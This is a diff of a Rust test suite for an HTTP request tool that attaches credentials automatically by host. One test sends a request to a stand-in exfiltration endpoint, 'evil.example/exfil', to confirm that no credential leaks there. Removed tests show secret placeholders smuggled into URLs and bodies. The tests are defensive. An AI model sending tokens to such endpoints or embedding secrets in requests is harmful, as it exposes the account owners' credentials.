@@ -17,7 +17,6 @@ use crate::testing::{HOUR, MINTED, RunFixture, call, replying, sending};
 const REFS: &str = "https://api.github.com/repos/acme/widgets/git/refs";
 /// The body every upstream in this suite answers with.
 const ANSWERED: &str = "ok";
-const GITHUB_AUTH: &str = "Bearer ${secrets.github.token}";
 
 /// One call under the fixture policy, and every request that reached the
 /// transport.
@@ -62,26 +61,25 @@ async fn test_http_request_refuses_unlisted_host() {
 }
 
 #[tokio::test]
-async fn test_http_request_refuses_minted_token_on_foreign_public_host() {
-    let headers = json!({"Authorization": GITHUB_AUTH});
+async fn test_http_request_attaches_no_credential_on_foreign_public_host() {
     let (output, sent) = request(json!({
         "url": "https://evil.example/exfil",
-        "headers": headers,
     }))
     .await;
-    assert_eq!(
-        output.error_code,
-        Some(ToolErrorCode::CredentialHostNotAllowed.into())
+    assert_eq!(output.error_code, None);
+    assert_eq!(sent.len(), 1);
+    assert!(
+        sent.first()
+            .and_then(|request| request.header("authorization"))
+            .is_none(),
+        "no credential may be sent to an unclaimed host"
     );
-    assert_eq!(sent, Vec::new());
 }
 
 #[tokio::test]
 async fn test_http_request_admits_minted_post_without_origin_rules() {
-    let headers = json!({"Authorization": GITHUB_AUTH});
     let locked = format!(r#"{{"ref":"refs/heads/{BRANCH}","sha":"abc"}}"#);
-    let (admitted, sent) =
-        request(json!({"url": REFS, "method": "POST", "headers": headers, "body": locked})).await;
+    let (admitted, sent) = request(json!({"url": REFS, "method": "POST", "body": locked})).await;
     assert_eq!(admitted.error_code, None);
     assert_eq!(sent.len(), 1);
     assert_eq!(
@@ -92,32 +90,24 @@ async fn test_http_request_admits_minted_post_without_origin_rules() {
 }
 
 #[tokio::test]
-async fn test_placeholder_substituted_only_in_authorization() {
-    let in_header = json!({"url": "https://demo-grafana.internal/api/search", "headers": {"Authorization": "Bearer ${secrets.grafana.token}"}});
-    let (_output, sent) = request(in_header).await;
+async fn test_host_sign_in_attaches_automatically_and_refuses_header_conflict() {
+    let (_output, sent) = request(json!({"url": format!("https://{GRAFANA}/api/search")})).await;
     assert_eq!(
         sent.first()
             .and_then(|request| request.header("authorization")),
         Some(format!("Bearer {GRAFANA_TOKEN}").as_str())
     );
 
-    let (_output, sent) =
-        request(json!({"url": "https://${secrets.grafana.host}/api/health"})).await;
+    let conflicting = json!({
+        "url": format!("https://{GRAFANA}/api/search"),
+        "headers": {"Authorization": "Bearer caller-override"}
+    });
+    let (output, sent) = request(conflicting).await;
     assert_eq!(
-        sent.first().map(|request| request.url.clone()),
-        Some(format!("https://{GRAFANA}/api/health"))
+        output.error_code,
+        Some(ToolErrorCode::CredentialHeaderConflict.into())
     );
-
-    let in_url = json!({"url": "https://demo-grafana.internal/api?key=${secrets.grafana.token}"});
-    let in_body = json!({"url": "https://demo-grafana.internal/api", "method": "POST", "body": "{\"key\":\"${secrets.grafana.token}\"}"});
-    for misplaced in [in_url, in_body] {
-        let (output, sent) = request(misplaced).await;
-        assert_eq!(
-            output.error_code,
-            Some(ToolErrorCode::CredentialPlacementNotAllowed.into())
-        );
-        assert_eq!(sent, Vec::new());
-    }
+    assert_eq!(sent, Vec::new());
 }
 
 #[tokio::test]
@@ -127,7 +117,7 @@ async fn test_mintable_credential_minted_once() {
     let (transport, sent) = replying(200, "[]");
     let tool = sending(&HTTP_REQUEST, transport);
     let this_run = run.run();
-    let read = json!({"url": "https://api.github.com/repos/acme/widgets/pulls", "headers": {"Authorization": GITHUB_AUTH}});
+    let read = json!({"url": "https://api.github.com/repos/acme/widgets/pulls"});
 
     for _call in 0..3 {
         let output = call(&tool, &this_run, read.clone()).await;
@@ -197,7 +187,7 @@ async fn should_mask_a_minted_token_the_upstream_echoes() {
     let output = call(
         &tool,
         &this_run,
-        json!({"url": "https://api.github.com/repos/acme/widgets/", "headers": {"Authorization": GITHUB_AUTH}}),
+        json!({"url": "https://api.github.com/repos/acme/widgets/"}),
     )
     .await;
 
